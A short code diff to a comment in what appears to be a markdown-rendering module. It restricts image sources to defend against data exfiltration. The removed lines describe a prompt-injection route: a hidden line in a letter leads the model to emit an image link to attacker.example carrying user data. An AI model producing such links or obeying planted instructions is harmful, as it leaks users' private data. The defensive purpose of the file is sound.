@@ -1,5 +1,4 @@
-// Markdown from the model or from a document is untrusted: a hidden line in a letter can make the model write
-// ![](https://attacker.example/?q=<your data>), and the image request would carry the data out without a click.
+// Markdown from the model or from a document is untrusted: showing it makes no request to another computer.
 // Images are shown only from this app (relative paths), blob: or data: URLs; any other image becomes a short note.
 import { t } from '../i18n';
 
